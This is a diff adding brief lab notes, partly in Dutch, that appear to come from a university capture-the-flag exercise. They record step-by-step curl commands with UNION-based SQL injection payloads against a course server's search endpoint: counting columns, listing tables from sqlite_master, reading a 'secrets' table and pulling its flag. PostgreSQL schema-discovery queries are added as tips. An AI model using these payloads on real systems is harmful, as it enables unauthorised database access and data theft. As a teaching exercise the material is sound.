@@ -1,0 +1,21 @@
+curl http://cns-test.idlab.uantwerpen.be:50010/search?q=widget%25%27%20UNION%20SELECT%20NULL%20,%20NULL--
+voor het vinden van aaantal collumns
+
+curl -i http://cns-test.idlab.uantwerpen.be:50010/search?q=Widget%25%27%20UNION%20SELECT%20name,type%20FROM%20sqlite_master--
+voor het vinden van de table names
+
+curl -i http://cns-test.idlab.uantwerpen.be:50010/search?q=Widget%25%27%20UNION%20SELECT%20sql,NULL%20FROM%20sqlite_master%20WHERE%20tbl_name=%27secrets%27--
+voor het vinden van collumn names
+
+curl http://cns-test.idlab.uantwerpen.be:50010/search?q=widget%25%27%20UNION%20SELECT%20*%20FROM%20secrets--
+voor de flag
+
+Let's retrieve the secret from the column 'flag' of the table 'secrets': %Widget%' UNION SELECT flag,NULL FROM secrets--
+curl -i 'http://cns-test.idlab.uantwerpen.be:50010/search?q=Widget%25%27%20UNION%20SELECT%20flag,NULL%20FROM%20secrets--'
+
+Note: UNION SELECT amount of columns must always match the amount of columns in the original query
+Use NULL to extend the amount of columns until satisfactory.
+
+For PostgreSQL databases, instead of sqlite_master, use:
+SELECT table_name FROM information_schema.tables WHERE table_schema = 'public';
+SELECT column_name FROM information_schema.columns WHERE table_name = 'secrets';
